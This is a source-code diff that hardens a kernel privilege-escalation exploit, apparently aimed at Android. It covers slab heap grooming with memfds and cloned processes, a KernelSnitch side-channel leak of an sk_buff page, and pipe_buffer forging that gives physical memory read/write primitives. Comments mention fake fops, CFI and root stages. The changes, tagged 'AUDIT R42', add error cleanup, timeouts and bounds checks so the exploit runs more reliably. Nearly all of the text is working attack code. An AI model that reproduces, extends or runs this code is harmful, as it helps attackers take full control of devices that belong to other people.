@@ -132,7 +132,8 @@ void resize_pipe_slots(int pipefd[2], size_t slots) {
 int make_pipe_object(int pipefd[2]) {
   pipefd[0] = -1;
   pipefd[1] = -1;
-  if (pipe(pipefd) != 0) {
+  /* AUDIT R42: pipe2(O_CLOEXEC) prevents leaking pipe fds into exec'd daemons. */
+  if (pipe2(pipefd, O_CLOEXEC) != 0) {
     pr_warning("make_pipe_object: pipe() failed errno=%d\n", errno);
     fsync(STDERR_FILENO);
     pipefd[0] = -1;
@@ -150,40 +151,42 @@ void alloc_pipe_object(int pipefd[2]) {
 /* shape_pipe_cache_once / shape_pipe_cache removed: dead code (rounds=0) */
 
 uintptr_t prepare_pipe_buffer_page_child(void) {
-  struct mm_ctx prep;
-  struct mm_ctx spray;
-  struct mm_ctx pre;
-  struct mm_ctx post;
+  /* AUDIT R42: zero-init all ctxs and track resources for child_fail cleanup. */
+  struct mm_ctx prep = {0}, spray = {0}, pre = {0}, post = {0};
   size_t objs_per_slab = ORDER3_SIZE / MM_STRUCT_SZ;
+  pid_t leak_child = -1;
+  int leak_memfd = -1;
+  int leak_reaped = 0;
+  unsigned char *buf = NULL;
+  int skb_sv[2] = {-1, -1};
+  int pcp_sv[2] = {-1, -1};
 
-  /*
-   * PKJ110 16.0.3: objs_per_slab-derived 192/36/5/6 lands pipebuf on
-   * kmalloc-cg-2k (gate ok, probe found=1 — run17/18). a.so's fixed
-   * 150/24/24/25 lands it on an unrelated kmem_cache (slab=
-   * 0xffffff8001cf8a00, gate FAILED — run20/21/28). Keep the derived
-   * counts; hard gate + retry handles the residual flakiness.
-   */
-  /* AUDIT P-5 (round 4): init_ctx now reports OOM instead of exiting. */
   if (init_ctx(&prep, 32 * objs_per_slab) != 0 ||
       init_ctx(&spray, (1 + MM_PARTIALS) * objs_per_slab) != 0 ||
       init_ctx(&pre, objs_per_slab - 1) != 0 ||
       init_ctx(&post, objs_per_slab) != 0) {
     pr_warning("pipe child: mm_ctx allocation failed — aborting groom\n");
     fsync(STDERR_FILENO);
-    free_ctx_storage(&prep);
-    free_ctx_storage(&spray);
-    free_ctx_storage(&pre);
-    free_ctx_storage(&post);
-    return (uintptr_t)-1;
+    goto child_fail;
   }
 
   for (size_t i = 0; i < prep.mm_cnt; i++) {
     prep.childs[i] = -1;
     prep.memfds[i] = clone_memfd();
+    if (prep.memfds[i] < 0) { // AUDIT R42: abort groom on clone_memfd failure
+      pr_warning("pipe child: prep clone_memfd failed at %zu errno=%d\n", i,
+                 errno);
+      goto child_fail;
+    }
   }
   for (size_t i = 0; i < spray.mm_cnt; i++) {
     spray.childs[i] = -1;
     spray.memfds[i] = clone_memfd();
+    if (spray.memfds[i] < 0) { // AUDIT R42
+      pr_warning("pipe child: spray clone_memfd failed at %zu errno=%d\n", i,
+                 errno);
+      goto child_fail;
+    }
   }
 
   setup_kernelsnitch();
@@ -191,26 +194,33 @@ uintptr_t prepare_pipe_buffer_page_child(void) {
   for (size_t i = 0; i < pre.mm_cnt; i++) {
     pre.childs[i] = -1;
     pre.memfds[i] = clone_memfd();
+    if (pre.memfds[i] < 0) { // AUDIT R42
+      pr_warning("pipe child: pre clone_memfd failed at %zu errno=%d\n", i,
+                 errno);
+      goto child_fail;
+    }
   }
-  pid_t leak_child = clone_leak_child();
-  /* AUDIT P-5 (round 4): clone_leak_child returns -1 instead of exiting now. */
+  leak_child = clone_leak_child();
   if (leak_child < 0) {
     pr_warning("pipe child: clone_leak_child failed errno=%d\n", errno);
     fsync(STDERR_FILENO);
-    return (uintptr_t)-1;
+    goto child_fail;
   }
   for (size_t i = 0; i < post.mm_cnt; i++) {
     post.childs[i] = -1;
     post.memfds[i] = clone_memfd();
+    if (post.memfds[i] < 0) { // AUDIT R42
+      pr_warning("pipe child: post clone_memfd failed at %zu errno=%d\n", i,
+                 errno);
+      goto child_fail;
+    }
   }
-  int leak_memfd = open_memfd(leak_child);
-  /* AUDIT P-5 (round 4): open_memfd now returns -1 on failure instead of
-   * exiting; the groom cannot succeed without it, so report and bail out. */
+  leak_memfd = open_memfd(leak_child);
   if (leak_memfd < 0) {
     pr_warning("pipe child: open_memfd(leak_child=%d) failed errno=%d\n",
                (int)leak_child, errno);
     fsync(STDERR_FILENO);
-    return (uintptr_t)-1;
+    goto child_fail;
   }
 
   for (size_t i = 0; i < pre.mm_cnt; i++) {
@@ -222,23 +232,39 @@ uintptr_t prepare_pipe_buffer_page_child(void) {
   for (size_t i = 0; i < spray.mm_cnt; i++) {
     kill_child(spray.childs[i]);
   }
-  CHK_EXIT(waitpid(leak_child, NULL, 0));
-
-  if (!kernelsnitch_collisions_ready()) {
-    /* AUDIT P-5 (round 4): child-side failure -> _exit, parent sees short
-     * read and returns -1. Was pr_error() -> exit(-1) in the CHILD. */
-    pr_warning("pipe child: KernelSnitch collision finding failed\n");
-    fsync(STDERR_FILENO);
-    return (uintptr_t)-1;
+  /* round 34 (CORE-F2): EINTR-safe waitpid. AUDIT R42: report failure via
+   * child_fail so the outer fork block reports to the parent and _exits. */
+  pid_t wr;
+  do {
+    wr = waitpid(leak_child, NULL, 0);
+  } while (wr < 0 && errno == EINTR);
+  if (wr >= 0) {
+    leak_reaped = 1;
+  } else {
+    pr_warning("pipe child: waitpid(leak_child) failed errno=%d\n", errno);
+    goto child_fail;
   }
 
-  unsigned char *buf = malloc(SKB_SEND_SIZE);
+  if (!kernelsnitch_collisions_ready()) {
+    pr_warning("pipe child: KernelSnitch collision finding failed\n");
+    fsync(STDERR_FILENO);
+    goto child_fail;
+  }
+
+  // AUDIT R42: check malloc before memset.
+  buf = malloc(SKB_SEND_SIZE);
+  if (!buf) {
+    pr_warning("pipe child: malloc(SKB_SEND_SIZE) failed — aborting\n");
+    fsync(STDERR_FILENO);
+    goto child_fail;
+  }
   memset(buf, 0x50, SKB_SEND_SIZE);
 
-  int skb_sv[2];
-  int pcp_sv[2];
-  CHK_EXIT(socketpair(AF_UNIX, SOCK_STREAM, 0, skb_sv));
-  CHK_EXIT(socketpair(AF_UNIX, SOCK_STREAM, 0, pcp_sv));
+  if (socketpair(AF_UNIX, SOCK_STREAM, 0, skb_sv) < 0 ||
+      socketpair(AF_UNIX, SOCK_STREAM, 0, pcp_sv) < 0) {
+    pr_warning("pipe child: socketpair failed errno=%d\n", errno);
+    goto child_fail;
+  }
 
   struct iovec iov;
   memset(&iov, 0, sizeof(iov));
@@ -250,58 +276,120 @@ uintptr_t prepare_pipe_buffer_page_child(void) {
   msg.msg_iov = &iov;
   msg.msg_iovlen = 1;
 
-  CHK_EXIT(sendmsg(pcp_sv[0], &msg, 0));
+  if (sendmsg(pcp_sv[0], &msg, 0) < 0) {
+    pr_warning("pipe child: initial sendmsg failed errno=%d\n", errno);
+    goto child_fail;
+  }
   pipe_child_pin_to_core(CORE);
 
   sched_yield();
   sched_yield();
   sched_yield();
   sched_yield();
+  // AUDIT R42: guard close() with fd >= 0 so we never call CHK_EXIT(close(-1)).
   for (size_t i = 0; i < pre.mm_cnt; i++) {
-    CHK_EXIT(close(pre.memfds[i]));
+    if (pre.memfds[i] >= 0) {
+      close(pre.memfds[i]);
+      pre.memfds[i] = -1;
+    }
   }
   for (size_t i = 0; i < post.mm_cnt - 1; i++) {
-    CHK_EXIT(close(post.memfds[i]));
+    if (post.memfds[i] >= 0) {
+      close(post.memfds[i]);
+      post.memfds[i] = -1;
+    }
   }
   for (size_t i = 0; i < spray.mm_cnt; i += objs_per_slab) {
-    CHK_EXIT(close(spray.memfds[i]));
+    if (spray.memfds[i] >= 0) {
+      close(spray.memfds[i]);
+      spray.memfds[i] = -1;
+    }
   }
-  CHK_EXIT(close(pcp_sv[0]));
-  CHK_EXIT(close(pcp_sv[1]));
+  if (pcp_sv[0] >= 0) {
+    close(pcp_sv[0]);
+    pcp_sv[0] = -1;
+  }
+  if (pcp_sv[1] >= 0) {
+    close(pcp_sv[1]);
+    pcp_sv[1] = -1;
+  }
 
   sched_yield();
   sched_yield();
   sched_yield();
   sched_yield();
-  CHK_EXIT(close(leak_memfd));
-  CHK_EXIT(sendmsg(skb_sv[0], &msg, 0));
+  if (leak_memfd >= 0) {
+    close(leak_memfd);
+    leak_memfd = -1;
+  }
+  if (sendmsg(skb_sv[0], &msg, 0) < 0) {
+    pr_warning("pipe child: skb reclaim sendmsg failed errno=%d\n", errno);
+    goto child_fail;
+  }
 
   run_kernelsnitch_bruteforce();
   uintptr_t leaked = cleanup_kernelsnitch();
   if (leaked == (uintptr_t)-1) {
-    /* AUDIT P-5 (round 4): child-side leak failure. Return -1 so the parent
-     * reports it; was pr_error() -> exit(-1) (plus an unreachable return 0). */
     pr_warning("pipe child: KernelSnitch sk_buff page leak failed\n");
     fsync(STDERR_FILENO);
-    return (uintptr_t)-1;
+    goto child_fail;
   }
   uintptr_t base = leaked & ~(ORDER3_SIZE - 1);
-
-  /* shape_pipe_cache() removed: dead code (PIPE_SHAPE_ROUNDS was 0) */
 
   for (size_t i = 0; i < PIPE_DRAIN; i++) {
     alloc_pipe_object(pipe_fds_drain[i]);
   }
 
   pipe_child_pin_to_core(CORE);
-  CHK_EXIT(close(skb_sv[0]));
-  CHK_EXIT(close(skb_sv[1]));
+  if (skb_sv[0] >= 0) {
+    close(skb_sv[0]);
+    skb_sv[0] = -1;
+  }
+  if (skb_sv[1] >= 0) {
+    close(skb_sv[1]);
+    skb_sv[1] = -1;
+  }
   for (size_t i = 0; i < PIPE_RECLAIM; i++) {
     alloc_pipe_object(pipe_fds_reclaim[i]);
   }
 
   free(buf);
   return base;
+
+child_fail:
+  /* AUDIT R42: release all child-owned memfds/sockets/buffers and return -1;
+   * the fork parent writes the failure and _exit()s immediately (no sleep). */
+  for (int k = 0; k < 2; k++) {
+    if (skb_sv[k] >= 0) {
+      close(skb_sv[k]);
+      skb_sv[k] = -1;
+    }
+    if (pcp_sv[k] >= 0) {
+      close(pcp_sv[k]);
+      pcp_sv[k] = -1;
+    }
+  }
+  if (leak_memfd >= 0) {
+    close(leak_memfd);
+    leak_memfd = -1;
+  }
+  struct mm_ctx *ctxs[4] = {&prep, &spray, &pre, &post};
+  for (int c = 0; c < 4; c++) {
+    if (ctxs[c]->memfds) {
+      for (size_t i = 0; i < ctxs[c]->mm_cnt; i++) {
+        if (ctxs[c]->memfds[i] >= 0) {
+          close(ctxs[c]->memfds[i]);
+          ctxs[c]->memfds[i] = -1;
+        }
+      }
+    }
+    free_ctx_storage(ctxs[c]);
+  }
+  if (leak_child > 0 && !leak_reaped) {
+    kill_child(leak_child);
+  }
+  free(buf);
+  return (uintptr_t)-1;
 }
 
 /*
@@ -401,11 +489,14 @@ uintptr_t prepare_pipe_buffer_page(void) {
    *   main.c:324 (KERNELSNITCH_ONLY diag) -> prints leak failed
    * so returning -1 is the correct contract; it just was never used.
    */
-  int result_pipe[2];
-  if (pipe(result_pipe) != 0) {
-    pr_warning("phys step: pipe() failed errno=%d — cannot prepare pipe page\n",
+  int result_pipe[2] = {-1, -1};
+  /* AUDIT R42: O_CLOEXEC pipe2 and unified cleanup on pipe/fork/read failures. */
+  if (pipe2(result_pipe, O_CLOEXEC) != 0) {
+    pr_warning("phys step: pipe2() failed errno=%d — cannot prepare pipe page\n",
                errno);
     fsync(STDERR_FILENO);
+    close_pipe_objects();
+    pipe_objects_ready = 0;
     return (uintptr_t)-1;
   }
   pid_t child = fork();
@@ -413,73 +504,123 @@ uintptr_t prepare_pipe_buffer_page(void) {
     pr_warning("phys step: fork() failed errno=%d — cannot prepare pipe page\n",
                errno);
     fsync(STDERR_FILENO);
-    close(result_pipe[0]);
-    close(result_pipe[1]);
+    if (result_pipe[0] >= 0) close(result_pipe[0]);
+    if (result_pipe[1] >= 0) close(result_pipe[1]);
+    close_pipe_objects();
+    pipe_objects_ready = 0;
     return (uintptr_t)-1;
   }
   if (child == 0) {
-    close(result_pipe[0]);
+    /* This child never touches ashmem fops: it only prepares the pipe page,
+     * reports its base, and sleeps. Disarm the inherited dirty guard so an
+     * external timeout SIGTERM terminates it cleanly instead of parking it
+     * here for the full 20-minute loop. The parent's guard stays armed. */
+    disarm_kernel_dirty_guard();
+    if (result_pipe[0] >= 0) close(result_pipe[0]);
     uintptr_t base = prepare_pipe_buffer_page_child();
     if (base == 0 || base == (uintptr_t)-1) {
-      /* Report the failure explicitly instead of writing a bogus base that
-       * the parent would treat as a real leak. */
       base = (uintptr_t)-1;
     }
     ssize_t wr = write(result_pipe[1], &base, sizeof(base));
-    /*
-     * AUDIT D-2 (round 5, 2026-12-12): this used to be `for (;;) sleep(60)`.
-     *
-     * The child must outlive the read() above (it keeps the mm_ctx groom's
-     * address space — and therefore the pipe_buffer page — alive while the
-     * parent records the leaked base), and nothing more. But an UNBOUNDED
-     * sleep leaks the child whenever the exploit leaves without reaching
-     * reset_pipe_attempt() or main.c's kill:
-     *
-     *   - tools/start.sh's documented `timeout 115` SIGKILLs the payload's
-     *     process group (SIGKILL cannot be trapped), and
-     *   - try_cfi_stage()'s fail: block and main.c's early returns never
-     *     touch pipe_prepare_child.
-     *
-     * A leaked child then sleeps forever, pinning the groom (tens of MB of
-     * mm_struct slab plus memfds) and waking every 60s for the rest of the
-     * uptime. That is a real, permanent power/memory cost attributable to the
-     * exploit, and it is the only one in this file that survives the run.
-     *
-     * Bound the lifetime instead. The parent's run is capped at 115s by
-     * start.sh, so 20 minutes is a 10x margin and still terminates; the wake
-     * cost of `sleep(60)` in the meantime is negligible.
-     *
-     * Do NOT use PR_SET_PDEATHSIG here, tempting as it looks: it is bound to
-     * the CREATING THREAD, not the process. prepare_pipe_buffer_page() is
-     * reached both from the main thread and from waiter_thread (via
-     * install_pipe_physrw), and waiter_thread RETURNS once route_done is set.
-     * The kernel would then SIGKILL this child while install_pipe_physrw's
-     * page is still needed by the secureguard/UMH stages that run afterwards,
-     * freeing the page out from under the live physrw mapping. Not testable
-     * on-device right now, and not worth trading a correctness risk for a
-     * power fix.
-     */
+    (void)wr;
+    /* AUDIT R42: close result_pipe write end immediately after reporting. */
+    close(result_pipe[1]);
+    if (base == (uintptr_t)-1) {
+      /* AUDIT R42: only a VALID base keeps the groom alive. On failure exit
+       * immediately (already cleaned up inside the child helper). */
+      _exit(1);
+    }
     for (int i = 0; i < 20; i++) {
       sleep(60);
     }
     _exit(0);
-    (void)wr; /* unreachable */
   }
 
   pipe_prepare_child = child;
-  close(result_pipe[1]); /* parent's copy; ignore errors, the read decides */
+  close(result_pipe[1]);
+  result_pipe[1] = -1;
+
+  /* AUDIT R42: non-blocking read with 30s total budget; every 100ms check
+   * whether the child exited without reporting (waitpid WNOHANG liveness). */
+  int rfl = fcntl(result_pipe[0], F_GETFL);
+  if (rfl >= 0) {
+    fcntl(result_pipe[0], F_SETFL, rfl | O_NONBLOCK);
+  }
   uintptr_t base = 0;
-  ssize_t got = read(result_pipe[0], &base, sizeof(base));
+  size_t got = 0;
+  int child_reaped = 0;
+  struct timespec ts_start, ts_now;
+  clock_gettime(CLOCK_MONOTONIC, &ts_start);
+  int64_t deadline_ms = (int64_t)ts_start.tv_sec * 1000 + ts_start.tv_nsec / 1000000 + 30000;
+  while (got < sizeof(base)) {
+    clock_gettime(CLOCK_MONOTONIC, &ts_now);
+    int64_t now_ms = (int64_t)ts_now.tv_sec * 1000 + ts_now.tv_nsec / 1000000;
+    int64_t rem_ms = deadline_ms - now_ms;
+    if (rem_ms <= 0) {
+      pr_warning("phys step: pipe page base report TIMEOUT after 30s (got=%zu)\n", got);
+      break;
+    }
+    int st = 0;
+    pid_t wp = waitpid(pipe_prepare_child, &st, WNOHANG);
+    if (wp == pipe_prepare_child || (wp < 0 && errno != EINTR)) {
+      child_reaped = 1;
+      pipe_prepare_child = -1;
+    }
+    struct pollfd rpfd = { .fd = result_pipe[0], .events = POLLIN, .revents = 0 };
+    int ptimeout = rem_ms < 100 ? (int)rem_ms : 100;
+    int pr = poll(&rpfd, 1, ptimeout);
+    if (pr < 0) {
+      if (errno == EINTR) continue;
+      break;
+    }
+    if (pr > 0 && (rpfd.revents & (POLLIN | POLLHUP | POLLERR))) {
+      ssize_t n = read(result_pipe[0], (char *)&base + got, sizeof(base) - got);
+      if (n > 0) {
+        got += (size_t)n;
+        continue;
+      }
+      if (n == 0) {
+        pr_warning("phys step: result_pipe EOF before full base (got=%zu)\n", got);
+        break;
+      }
+      if (errno != EAGAIN && errno != EWOULDBLOCK && errno != EINTR) {
+        break;
+      }
+    }
+    if (child_reaped && got < sizeof(base)) {
+      /* Child exited and pipe drained of a full base — never block waiting. */
+      ssize_t n = read(result_pipe[0], (char *)&base + got, sizeof(base) - got);
+      if (n > 0) {
+        got += (size_t)n;
+        continue;
+      }
+      pr_warning("phys step: pipe page child exited without base (got=%zu)\n", got);
+      break;
+    }
+  }
   close(result_pipe[0]);
-  if (got != (ssize_t)sizeof(base)) {
-    /*
-     * AUDIT P-4 (round 4): was pr_error() -> exit. This is the PARENT, inside
-     * the fake-fops window. Return -1 so install_pipe_physrw() reports failure
-     * and try_cfi_stage() restores the real table.
-     */
-    pr_warning("phys step: pipe page child did not report base (got=%zd) — "
-               "returning failure to the caller\n", got);
+  result_pipe[0] = -1;
+
+  if (got != sizeof(base) || base == 0 || base == (uintptr_t)-1) {
+    /* AUDIT R42: unified failure cleanup — close created pipe objects and
+     * kill/bounded-reap pipe_prepare_child before returning failure. */
+    pr_warning("phys step: pipe page prepare failed (got=%zu base=%016llx) — "
+               "cleaning up and returning failure\n",
+               got, (unsigned long long)base);
     fsync(STDERR_FILENO);
+    if (pipe_prepare_child > 0) {
+      kill(pipe_prepare_child, SIGKILL);
+      for (int i = 0; i < 50; i++) {
+        pid_t wp = waitpid(pipe_prepare_child, NULL, WNOHANG);
+        if (wp == pipe_prepare_child || (wp < 0 && errno != EINTR)) {
+          break;
+        }
+        usleep(100000);
+      }
+      pipe_prepare_child = -1;
+    }
+    close_pipe_objects();
+    pipe_objects_ready = 0;
     return (uintptr_t)-1;
   }
   return base;
@@ -488,7 +629,11 @@ uintptr_t prepare_pipe_buffer_page(void) {
 void reset_pipe_attempt(void) {
   if (pipe_prepare_child > 0) {
     kill(pipe_prepare_child, SIGKILL);
-    waitpid(pipe_prepare_child, NULL, 0);
+    /* round 32 (CROSS-F4): retry on EINTR — the crash guard has no
+     * SA_RESTART, and a signal must not make us abandon the reap. */
+    while (waitpid(pipe_prepare_child, NULL, 0) < 0 && errno == EINTR) {
+      /* retry */
+    }
     pipe_prepare_child = -1;
   }
 
@@ -761,46 +906,73 @@ static int pipe_restore_slot(int fd, uintptr_t buf_addr,
   return 0; /* unreachable */
 }
 
+/* AUDIT R42: O_NONBLOCK + poll deadline loop — no SIGALRM/alarm interference. */
 static ssize_t pipe_timed_read(int rfd, void *out, size_t len, int timeout_ms) {
-  struct pollfd pfd;
-  pfd.fd = rfd;
-  pfd.events = POLLIN;
-  pfd.revents = 0;
-  int pr = poll(&pfd, 1, timeout_ms);
-  if (pr == 0) {
-    return -2;
-  }
-  if (pr < 0) {
+  int flags = fcntl(rfd, F_GETFL);
+  if (flags < 0 || fcntl(rfd, F_SETFL, flags | O_NONBLOCK) < 0) {
     return -1;
   }
-  if (!(pfd.revents & (POLLIN | POLLHUP | POLLERR))) {
-    return -2;
+  struct timespec ts;
+  clock_gettime(CLOCK_MONOTONIC, &ts);
+  int64_t deadline_ms = (int64_t)ts.tv_sec * 1000 + ts.tv_nsec / 1000000 + timeout_ms;
+  size_t total = 0;
+  ssize_t ret = -2;
+  while (total < len) {
+    clock_gettime(CLOCK_MONOTONIC, &ts);
+    int64_t now_ms = (int64_t)ts.tv_sec * 1000 + ts.tv_nsec / 1000000;
+    int64_t rem_ms = deadline_ms - now_ms;
+    if (rem_ms <= 0) {
+      ret = -2;
+      break;
+    }
+    struct pollfd pfd = { .fd = rfd, .events = POLLIN, .revents = 0 };
+    int pr = poll(&pfd, 1, (int)rem_ms);
+    if (pr < 0) {
+      if (errno == EINTR) continue;
+      ret = -1;
+      break;
+    }
+    if (pr == 0) {
+      ret = -2;
+      break;
+    }
+    if (pfd.revents & POLLNVAL) {
+      ret = -1;
+      break;
+    }
+    ssize_t n = read(rfd, (char *)out + total, len - total);
+    if (n > 0) {
+      total += (size_t)n;
+      if (total == len) {
+        ret = (ssize_t)total;
+        break;
+      }
+      continue;
+    }
+    if (n == 0) {
+      /* EOF / peer closed: return what we got (short read fails caller). */
+      ret = (ssize_t)total;
+      break;
+    }
+    if (errno == EAGAIN || errno == EWOULDBLOCK || errno == EINTR) {
+      continue;
+    }
+    ret = -1;
+    break;
   }
-  struct sigaction sa_old;
-  struct sigaction sa_new;
-  memset(&sa_new, 0, sizeof(sa_new));
-  sa_new.sa_handler = pipe_alarm_nop;
-  sigemptyset(&sa_new.sa_mask);
-  sa_new.sa_flags = 0; /* no SA_RESTART: read() gets EINTR */
-  sigaction(SIGALRM, &sa_new, &sa_old);
-  alarm(2);
-  ssize_t n = read(rfd, out, len);
-  alarm(0);
-  sigaction(SIGALRM, &sa_old, NULL);
-  if (n < 0 && errno == EINTR) {
-    pr_warning("pipe_timed_read EINTR (alarm) fd=%d len=%zu\n", rfd, len);
-    fsync(STDERR_FILENO);
-    return -1;
-  }
-  if (n < 0) {
-    return -1;
-  }
-  return n;
+  fcntl(rfd, F_SETFL, flags);
+  return ret;
 }
 
 int pipe_phys_read(
     int fd, int pipefd[2], uintptr_t buf_addr, uintptr_t direct_addr,
     void *out, size_t len) {
+  /* AUDIT R42: reject boundary-exhausting/empty reads and bad target classes. */
+  size_t off = (size_t)(direct_addr & (PAGE_SIZE - 1));
+  if (len == 0 || off + len >= PAGE_SIZE ||
+      !is_direct_ptr(direct_addr) || is_image_alias_ptr(direct_addr)) {
+    return 0;
+  }
   struct user_pipe_buffer saved;
   if (kernel_read_data(fd, buf_addr, &saved, sizeof(saved)) !=
       (ssize_t)sizeof(saved)) {
@@ -918,6 +1090,12 @@ static void pipe_drain_bytes(int pipefd[2], size_t nbytes) {
 int pipe_phys_write(
     int fd, int pipefd[2], uintptr_t buf_addr, uintptr_t direct_addr,
     const void *data, size_t len) {
+  /* AUDIT R42: reject empty/overflowing writes and bad target classes. */
+  size_t off = (size_t)(direct_addr & (PAGE_SIZE - 1));
+  if (len == 0 || off + len > PAGE_SIZE ||
+      !is_direct_ptr(direct_addr) || is_image_alias_ptr(direct_addr)) {
+    return 0;
+  }
   struct user_pipe_buffer saved;
   if (kernel_read_data(fd, buf_addr, &saved, sizeof(saved)) !=
       (ssize_t)sizeof(saved)) {
@@ -966,18 +1144,44 @@ int pipe_phys_write(
   wpfd.events = POLLOUT;
   wpfd.revents = 0;
   int wpr = poll(&wpfd, 1, 300);
-  if (wpr == 0 || wpr < 0 || !(wpfd.revents & (POLLOUT | POLLERR | POLLHUP))) {
-    pr_warning("pipe_phys_write TIMEOUT buf=%016llx target=%016llx len=%zu "
+  /* AUDIT R42: require pure POLLOUT — POLLERR/POLLHUP must restore and bail. */
+  if (!(wpr > 0 && (wpfd.revents & POLLOUT) &&
+        !(wpfd.revents & (POLLERR | POLLHUP)))) {
+    pr_warning("pipe_phys_write TIMEOUT/poll-err buf=%016llx target=%016llx len=%zu "
                "poll=%d revents=0x%x\n",
                (unsigned long long)buf_addr,
                (unsigned long long)direct_addr, len, wpr, wpfd.revents);
     fsync(STDERR_FILENO);
-    if (!pipe_restore_slot(fd, buf_addr, &saved, "pipe_phys_write TIMEOUT")) {
+    if (!pipe_restore_slot(fd, buf_addr, &saved, "pipe_phys_write poll fail")) {
       return 0;
     }
     return 0;
   }
+  /* AUDIT R42: block SIGPIPE on this thread while writing, consume any pending
+   * SIGPIPE with zero-timeout sigtimedwait before restoring the mask, and arm
+   * a 2s alarm (saving/restoring the prior SIGALRM handler) against a stuck write
+   * so write always returns and pipe_restore_slot below always runs. */
+  sigset_t wp_sigset, wp_oldmask;
+  sigemptyset(&wp_sigset);
+  sigaddset(&wp_sigset, SIGPIPE);
+  pthread_sigmask(SIG_BLOCK, &wp_sigset, &wp_oldmask);
+  struct sigaction wp_sa_new, wp_sa_old;
+  memset(&wp_sa_new, 0, sizeof(wp_sa_new));
+  wp_sa_new.sa_handler = pipe_alarm_nop;
+  sigemptyset(&wp_sa_new.sa_mask);
+  wp_sa_new.sa_flags = 0; /* no SA_RESTART: alarm interrupts a stuck write */
+  sigaction(SIGALRM, &wp_sa_new, &wp_sa_old);
+  alarm(2);
   ssize_t wrote = write(pipefd[1], data, len);
+  alarm(0);
+  sigaction(SIGALRM, &wp_sa_old, NULL);
+  {
+    struct timespec wp_zero_ts = {0, 0};
+    while (sigtimedwait(&wp_sigset, NULL, &wp_zero_ts) < 0 && errno == EINTR) {
+      /* retry zero-timeout drain of a pending SIGPIPE */
+    }
+  }
+  pthread_sigmask(SIG_SETMASK, &wp_oldmask, NULL);
   int ok = wrote == (ssize_t)len;
   /*
    * NO drain here — and this is the fix for run48 root-stage TIMEOUTs.
@@ -1021,10 +1225,12 @@ void forge_pipe_buffers_on_page(
 }
 
 int pipe_phys_read_data(int fd, uintptr_t direct_addr, void *out, size_t len) {
-  if (pipebuf_page_base == 0 || pipebuf_pipe_idx < 0) {
+  // AUDIT R42: also reject len == 0 and out-of-range pipe index.
+  if (pipebuf_page_base == 0 || pipebuf_pipe_idx < 0 ||
+      pipebuf_pipe_idx >= PIPE_RECLAIM) {
     return 0;
   }
-  if (!is_direct_ptr(direct_addr) || is_image_alias_ptr(direct_addr) ||
+  if (len == 0 || !is_direct_ptr(direct_addr) || is_image_alias_ptr(direct_addr) ||
       (direct_addr & (PAGE_SIZE - 1)) + len > PAGE_SIZE) {
     return 0;
   }
@@ -1046,52 +1252,40 @@ int pipe_phys_read_data(int fd, uintptr_t direct_addr, void *out, size_t len) {
     return 0;
   }
 
-  if (pipebuf_addr) {
-    int *pipefd = pipe_fds_reclaim[pipebuf_pipe_idx];
-    return pipe_phys_read(fd, pipefd, pipebuf_addr, direct_addr, out, len);
-  } else {
-    forge_pipe_buffers_on_page(fd, pipebuf_page_base, direct_addr, len, 0);
-    ssize_t got = pipe_timed_read(pipe_fds_reclaim[pipebuf_pipe_idx][0], out,
-                                  len, 300);
-    if (got == -2) {
-      pr_warning("pipe_phys_read_data TIMEOUT(forge-all) target=%016llx "
-                 "len=%zu idx=%d pipebuf=%016llx\n",
-                 (unsigned long long)direct_addr, len, pipebuf_pipe_idx,
-                 (unsigned long long)pipebuf_page_base);
-      fsync(STDERR_FILENO);
-      return 0;
-    }
-    return got == (ssize_t)len;
+  if (!pipebuf_addr) {
+    // AUDIT R42: never blind-forge the whole page (no slot restore guarantee).
+    pr_warning("pipe_phys_read_data refusing blind page forge target=%016llx "
+               "len=%zu (pipebuf_addr unknown)\n",
+               (unsigned long long)direct_addr, len);
+    fsync(STDERR_FILENO);
+    return 0;
   }
+  int *pipefd = pipe_fds_reclaim[pipebuf_pipe_idx];
+  return pipe_phys_read(fd, pipefd, pipebuf_addr, direct_addr, out, len);
 }
 
 int pipe_phys_write_data(
     int fd, uintptr_t direct_addr, const void *data, size_t len) {
-  if (pipebuf_page_base == 0 || pipebuf_pipe_idx < 0) {
+  // AUDIT R42: guard pipebuf_pipe_idx range and keep len==0 rejection.
+  if (pipebuf_page_base == 0 || pipebuf_pipe_idx < 0 ||
+      pipebuf_pipe_idx >= PIPE_RECLAIM) {
     return 0;
   }
-  if (!is_direct_ptr(direct_addr) || is_image_alias_ptr(direct_addr) ||
+  if (len == 0 || !is_direct_ptr(direct_addr) || is_image_alias_ptr(direct_addr) ||
       (direct_addr & (PAGE_SIZE - 1)) + len > PAGE_SIZE) {
     return 0;
   }
-  /* AUDIT (2026-12-05): a zero-length write would report success without
-   * doing anything. */
-  if (len == 0) {
+
+  if (!pipebuf_addr) {
+    // AUDIT R42: never blind-forge the whole page (no slot restore guarantee).
+    pr_warning("pipe_phys_write_data refusing blind page forge target=%016llx "
+               "len=%zu (pipebuf_addr unknown)\n",
+               (unsigned long long)direct_addr, len);
+    fsync(STDERR_FILENO);
     return 0;
   }
-
-  if (pipebuf_addr) {
-    int *pipefd = pipe_fds_reclaim[pipebuf_pipe_idx];
-    return pipe_phys_write(fd, pipefd, pipebuf_addr, direct_addr, data, len);
-  } else {
-    int *pipefd = pipe_fds_reclaim[pipebuf_pipe_idx];
-    forge_pipe_buffers_on_page(fd, pipebuf_page_base, direct_addr, len, 1);
-    ssize_t wrote = write(pipefd[1], data, len);
-    if (wrote == (ssize_t)len && wrote > 0) {
-      pipe_drain_bytes(pipefd, (size_t)wrote);
-    }
-    return wrote == (ssize_t)len;
-  }
+  int *pipefd = pipe_fds_reclaim[pipebuf_pipe_idx];
+  return pipe_phys_write(fd, pipefd, pipebuf_addr, direct_addr, data, len);
 }
 
 uint64_t pipe_read64(int fd, uintptr_t direct_addr) {
